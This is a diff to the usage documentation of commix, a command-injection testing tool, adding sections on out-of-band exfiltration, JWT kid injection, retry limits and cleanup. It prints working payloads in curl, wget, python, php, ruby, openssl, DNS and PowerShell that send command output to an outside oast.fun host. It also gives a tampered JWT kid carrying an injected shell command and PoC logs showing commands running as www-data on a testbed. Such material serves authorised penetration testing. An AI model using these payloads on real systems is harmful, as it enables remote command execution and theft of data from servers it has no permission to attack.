+> - `openssl` is the client of last resort, for a host carrying no HTTP client and no interpreter at all - and unlike a raw socket it speaks TLS, so an HTTPS server is still in reach. It writes the request onto the connection itself, counting the output first so the length header can precede the body. Because `s_client` opens a TLS connection and has no plaintext mode, it is only offered where the server is reached over HTTPS - against an [`--oob-scheme`](https://github.com/commixproject/commix/wiki/Usage#out-of-band-scheme) of `http` it would hand a handshake to a port that speaks none, so it is left out.
 
 ```bash
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --oob --oob-transport="dns"
@@ -3558,6 +3825,62 @@ Parameter: addr (GET)
  * Type: Blind command injection
  * Payload: NBF;nslookup 2qmfcylkyx2l58rewue7xjsdazgxqjtqq.oast.fun;getent hosts 2qmfcylkyx2l58rewue7xjsdazgxqjtqq.oast.fun;host 2qmfcylkyx2l58rewue7xjsdazgxqjtqq.oast.fun;ping -c1 2qmfcylkyx2l58rewue7xjsdazgxqjtqq.oast.fun;
 ```
+
+```bash
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --oob --oob-transport="php"
+```
+
+**What each client sends.** Two shapes matter. The first proves a command ran: the URL carries a sum the shell works out before the client is handed the string, so an appliance that merely replays a URL it found in a parameter is told apart from a target that really executed something. Over HTTPS the clients that check certificates are told not to, since a target reached that way rarely has a store to check against and failing on it would cost the whole transport:
+
+```text
+php -r "file_get_contents('https://<token>.oast.fun/TAG$((1000+337))TAG',false,stream_context_create(array('ssl'=>array('verify_peer'=>false,'verify_peer_name'=>false))));"
+```
+
+The second carries a command's output back. These are the exfiltration payloads each client builds, for `id` against an HTTPS server:
+
+```text
+curl        (id)|curl -s --data-binary @- https://<token>.oast.fun/
+
+wget        wget -qO- --post-data="$(id)" https://<token>.oast.fun/
+
+python      (id)|python3 -c "import ssl,sys,urllib.request;setattr(ssl,'_create_default_https_context',
+            getattr(ssl,'_create_unverified_context',None));urllib.request.urlopen(
+            'https://<token>.oast.fun/',data=sys.stdin.buffer.read())"
+
+php         (id)|php -r "file_get_contents('https://<token>.oast.fun/',false,stream_context_create(array(
+            'http'=>array('method'=>'POST','content'=>file_get_contents('php://stdin')),
+            'ssl'=>array('verify_peer'=>false,'verify_peer_name'=>false))));"
+
+ruby        (id)|ruby -rnet/http -ropenssl -e "u=URI('https://<token>.oast.fun/');
+            h=Net::HTTP.new(u.host,u.port);h.use_ssl=(u.scheme=='https');
+            h.verify_mode=OpenSSL::SSL::VERIFY_NONE;h.post(u.request_uri,STDIN.read)"
+
+openssl     OOBLEN=$(id);printf "POST / HTTP/1.0\r\nHost: <token>.oast.fun\r\n
+            Content-Length: ${#OOBLEN}\r\n\r\n%s" "$OOBLEN"|openssl s_client
+            -connect <token>.oast.fun:443 -servername <token>.oast.fun 2>/dev/null
+
+dns         (id)|od -An -v -tx1|tr -d ' \n'|fold -w60|cat -n|tr -d ' '|tr '\t' '.'|
+            xargs -I{} env H=<token>.oast.fun sh -c 'nslookup $0.$H||getent hosts $0.$H||
+            host $0.$H||ping -c1 $0.$H' {}
+
+powershell  powershell.exe -c iwr -Uri https://<token>.oast.fun/ -Method POST
+            -Body (cmd /c 'whoami'|Out-String) -UseBasicParsing
+```
+
+Each is wrapped in `(...)` so a compound command sends all of its output rather than only the last part. Three of them stand apart from the rest:
+
+- **`wget`** cannot post from standard input, so the output is substituted into the argument instead of piped.
+- **`openssl`** writes the request onto the connection itself. The length header has to precede the body, so the output is counted into a variable first rather than streamed - a server is not obliged to read a body off a closed connection.
+- **`dns`** has no body to put anything in. The output is hex-encoded, cut into 60-character chunks, numbered, and sent one lookup per chunk for the receiving end to put back in order - which is why it is the slowest of them, and the only one that needs more than a single request.
+
+**PoC (the `php` client's two payloads, run against PHP 5.5.9 on the testbed host with a local listener standing in for the out-of-band server):** the sum arrives worked out rather than as written, and the command's output arrives in the body:
+```text
+GET /TAG1337TAG
+POST / body=b'uid=33(www-data) gid=33(www-data) groups=33(www-data)\nLinux\n'
+```
+
+> [!NOTE]
+> - The `php` program is written with `array()` rather than the short `[]` form, so a target running PHP older than 5.4 can read it too.
 
 ### Out-of-band scheme
 
@@ -3701,6 +4024,84 @@ Used with `--crawl`, so that what is found is tested the way any other crawled t
 
 ```bash
 python commix.py --url="http://commix-testbed/scenarios/discovery/spa.php" --crawl=1 --mine-endpoints
+```
+
+### Audit the request's JSON Web Token
+Switch: `--jwt`
+
+A JSON Web Token carried in a request is a parameter like any other, and a few of its header fields are read by the target *before* anything has been authenticated. This switch finds the token the request already carries - looked for in the `GET`/`POST`/`Cookie` parameters first, then the HTTP headers - and reports what it declares.
+
+Most of the report is answered offline, from the token as it stands. Two of the findings are not, and are answered by asking the target itself - and nothing is signed for either: a signature is made unusable, or dropped.
+
+The target is first asked something that is not a token at all. Where it answers that exactly as it answers the real one, it is not reading the token, and nothing can be concluded from how it would answer a tampered one - so nothing is, and a warning says so. Where it does answer differently, two more questions are worth asking: does it take the same token back with a signature no key could have produced, and does it take one that declares itself unsigned? Either means the claims are being read without being checked.
+
+The field worth the most to this tool is `kid`. It names *which key to verify with*, so the target resolves it before checking the signature it would verify - and where that lookup is built by concatenation, it is an injection sink reached on every request, which is exactly what commix goes on to test.
+
+What is reported:
+
+| Finding | Severity | What it means |
+| --- | --- | --- |
+| The target accepts a signature that cannot be valid | `critical` | It never reads the signature, so the claims are taken as read. |
+| The target accepts an unsigned (`alg`:`none`) token | `critical` | The same, for a token that does not even claim to be signed. |
+| `alg` is `none` and no signature | `critical` | The token's claims carry no signature to check them against. |
+| Header carries `jku`, `x5u`, `jwk` or `x5c` | `high` | The key it is verified with is fetched from where the token says. |
+| No `exp` claim | `high` | The token does not expire. |
+| Asymmetric `alg` (`RS*`/`ES*`/`PS*`) | `info` | Worth checking the target does not also accept an HMAC one. |
+| Header carries `kid` | `info` | A key lookup worth testing as an injection point. |
+
+A finding read straight off the token is reported as `confirmed`; one that names something worth testing is reported as a `candidate`. The most severe come first, and only a real weakness is a warning.
+
+#### The `kid` candidate is then tested
+
+A `kid` named as worth testing is not left for you to wire up by hand. The parameter carrying the token is marked as carrying its `kid`, and from that point every technique the run would use goes at that one field - the token is rebuilt around each payload with its claims and its signature left exactly as they arrived.
+
+Nothing is re-signed, and nothing needs to be: this reaches the sink precisely because the target resolves `kid` to find a key *before* it has checked the signature that key would verify. Against a target that verifies first, the rebuilt token is simply refused and the field is reported as the candidate it was.
+
+The confirmation is commix's own - the field is reported as an injection point by the same machinery that reports any other parameter, and `--os-shell`, `--os-cmd` and the enumeration switches all work through it.
+
+> [!NOTE]
+> - Without this switch, a token in the request is still noticed - a single heuristic line names it and points here, said once per target.
+> - The report runs before detection, which then carries on as it always does.
+
+The testbed carries a scenario built around exactly this - [`jwt_kid.php`](https://github.com/commixproject/commix-testbed) issues a signed token whose `kid` names a key file, and resolves that name through a shell before the signature is checked:
+
+```bash
+python commix.py --url="http://commix-testbed/scenarios/stateful/jwt_kid.php" --cookie="session=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCIsImtpZCI6InByb2QucGVtIn0.eyJ1c2VyIjoiZ3Vlc3QifQ.sig" --level=2 --jwt --os-cmd="id"
+```
+
+**PoC (verified against `http://localhost:8081`, scenario `jwt_kid.php`):** the token the page issued is read out of the cookie, the target is asked what it makes of a tampered one, the `kid` is named as worth testing and then tested - and the command runs through that field. The cookie parameter needs `--level=2` to be reached at all, as any cookie does:
+```text
+[info] Found a JSON Web Token in the Cookie parameter (algorithm 'HS256').
+[warning] JWT confirmed [critical]: the target accepts a token whose signature cannot be valid (its claims are taken as read, so any of them can be restated).
+[warning] JWT confirmed [critical]: the target accepts an unsigned ('alg':'none') token (its claims are taken as read, so any of them can be restated).
+[warning] JWT confirmed [high]: no 'exp' claim (the token does not expire).
+[info] JWT candidate [info]: header carries 'kid' ('prod.pem') (a key lookup worth testing as an injection point).
+[info] Testing the 'session' parameter as the token's 'kid' from here on.
+[info] Cookie parameter 'session' appears to be injectable via results-based classic command injection technique.
+Execution output: 'uid=33(www-data) gid=33(www-data) groups=33(www-data)'
+```
+
+> [!NOTE]
+> - These two findings say what the target did with a tampered token, which is not the same as saying it was authenticated by one. A page that reads a token's fields without ever gating on them - `jwt_kid.php` is one - does genuinely accept any signature, and is reported as doing so.
+
+The payload that confirmed it, decoded, is the token as it arrived with one field changed - `{"alg": "HS256", "typ": "JWT", "kid": "prod.pem;echo CIAKPA$((57+74))$(echo CIAKPA)CIAKPA;"}` - carrying the original claims and the original signature after it.
+
+**PoC of a richer token (same switch):** `RS256`, a `jku`, a `kid` and no expiry:
+```text
+[info] Found a JSON Web Token in the Cookie parameter (algorithm 'RS256').
+[warning] JWT confirmed [high]: header carries 'jku' (the key it is verified with is fetched from where the token says).
+[warning] JWT confirmed [high]: no 'exp' claim (the token does not expire).
+[info] JWT candidate [info]: asymmetric algorithm 'RS256' (worth checking the target does not also accept an HMAC one).
+[info] JWT candidate [info]: header carries 'kid' ('keys/prod.pem') (a key lookup worth testing as an injection point).
+```
+
+**PoC without the switch (same request):** the token is still named, once, with the switch pointed at:
+```text
+[info] Heuristic (JWT) test shows that the request carries a JSON Web Token (re-run with the '--jwt' switch).
+[info] JWT weakness (info): asymmetric algorithm 'RS256'.
+[info] JWT weakness (high): header carries 'jku'.
+[info] JWT weakness (info): header carries 'kid' ('keys/prod.pem').
+[info] JWT weakness (high): no 'exp' claim.
 ```
 
 ### Skip the mathematic calculation during the detection phase
@@ -3863,29 +4264,25 @@ Left unset, the limit is the number of combinations there are to try, capped at 
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --failed-tries=3
 ```
 
-**PoC (verified against `http://localhost:8081`):** left unrestricted, all four techniques confirm;
-the document root write is still refused first, then the fallback to `/tmp/` succeeds well within
-three tries, so the file-based point is confirmed rather than abandoned:
+**PoC (verified against `http://localhost:8081`):** the document root cannot be worked out from the target, so the [directory menu](https://github.com/commixproject/commix/wiki/Usage#set-web-server-document-root-directory-for-file-operations) is offered and `--batch` takes its default. The first common location is writable here, so the write succeeds well inside the three tries and the file-based point is confirmed rather than abandoned:
 ```text
-Unable to write to '/var/www/html/'. Do you want to use '/tmp/' instead? [Y/n] Y
-Identified the following injection point with a total of 70 HTTP(S) requests:
+[warning] Unable to automatically retrieve the web server document root.
+What do you want to use for the writable directory?
+[1] Common location(s) ('/var/www/html/', '/var/www/localhost/public_html/', '/var/www/localhost/', ..., 10 total) (default)
+[2] Custom location(s)
+[3] Custom directory list file
+[4] Brute force search
+> 1
+[info] Attempting to create a file in common location(s) for execution output.
+[info] GET parameter 'addr' appears to be injectable via file-based blind command injection technique.
+Identified the following injection point(s) with a total of 63 HTTP(S) requests:
 Parameter: addr (GET)
- * Technique: Results-based
- * Type: Classic command injection
- * Payload: KNN;echo PGQCAT$((32+56))$(echo PGQCAT)PGQCAT;
-
- * Technique: Boolean-based
- * Type: Blind command injection
- * Payload: KNN;HFU="$(echo CXBMKG)";if [ ${#HFU} -eq 6 ];then echo LSZDZM;fi;
-
- * Technique: Time-based
- * Type: Blind command injection
- * Payload: KNN;HFU=$(echo BVKVQP);HFU1=${#HFU};sleep $((5*(6==$HFU1)));
-
  * Technique: File-based
  * Type: Blind command injection
- * Payload: KNN;HFU=$(echo MWUPND >/tmp/HRITHR.txt);HFU1=$(cat /tmp/HRITHR.txt);if [ 6 -eq ${#HFU1} ];then echo LSZDZM;fi;
+ * Payload: NWT;echo KQXVCF >/var/www/html/KQXVCF.txt;
 ```
+
+Where none of the directories tried can be written to, that is when the limit matters: the sweep stops after this many failures and offers a temporary directory instead, rather than working through every remaining boundary first.
 
 ### Run thorough tests only on positive heuristics
 Switch: `--smart`
@@ -4050,6 +4447,24 @@ This option safely removes all data stored by commix in its data directory, incl
 
 ```bash  
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --purge
+```
+
+### Remove what this run wrote to the target
+Switch: `--cleanup`
+
+This option removes a file `--file-write` wrote, or a registry value (or key) `--reg-add` wrote, right after confirming the write - not deferred to the end of the run, since the technique state a deferred removal would need to replay moves on as the run keeps testing other things. It is opt-in: without it, what you asked commix to write stays exactly where you put it.
+
+```bash
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1"  \
+--file-write="local.txt" --file-dest="/tmp/remote.txt" --cleanup
+```
+
+**PoC (verified against `http://localhost:8081`):** the file is written, confirmed, then removed - and independently checking the container afterwards shows it is actually gone, not just reported as gone:
+```text
+[info] Attempting to write the contents of file '/tmp/cleanup_test.txt' to the remote directory '/tmp/commix_cleanup_poc.txt'.
+[info] The file has been successfully created in remote directory: '/tmp/commix_cleanup_poc.txt'.
+[info] Cleaning up the file written to '/tmp/commix_cleanup_poc.txt'.
+[info] The file '/tmp/commix_cleanup_poc.txt' has been removed from the target.
 ```
 
 ### Adjust options for unstable connections
